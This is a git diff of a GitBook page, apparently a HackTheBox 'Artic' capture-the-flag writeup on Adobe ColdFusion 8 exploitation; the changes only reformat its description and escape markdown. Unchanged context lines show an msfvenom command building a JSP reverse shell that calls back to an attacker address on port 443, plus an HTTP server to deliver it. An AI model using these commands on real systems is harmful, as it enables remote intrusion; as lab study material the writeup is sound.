@@ -1,6 +1,8 @@
 ---
 description: >-
-  Artic HackTheBox Easy Windows machine writeup covering Adobe ColdFusion 8 exploitation, directory traversal, hash cracking, and abusing Scheduled Tasks - Creating malicious JSP file, with practical commands, foothold analysis, and privilege escalation notes.
+  Artic HackTheBox Easy Windows machine writeup covering Adobe ColdFusion 8
+  exploitation, directory traversal, hash cracking, and abusing Scheduled Tasks
+  - Creating malicious JSP file, with practical co
 icon: windows
 layout:
   width: default
@@ -21,7 +23,9 @@ layout:
   actions:
     visible: true
 ---
+
 # Artic HackTheBox Writeup
+
 {% hint style="warning" %}
 **Skills:**
 
@@ -130,7 +134,7 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 -f raw > shel
 
 <figure><img src="../../../.gitbook/assets/image (2399).png" alt="" width="563"><figcaption></figcaption></figure>
 
-** HTTP server to Transfer File:** To transfer the JSP file, we launch an HTTP server on our machine:
+\*\* HTTP server to Transfer File:\*\* To transfer the JSP file, we launch an HTTP server on our machine:
 
 ```bash
 python3 -m http.server 80
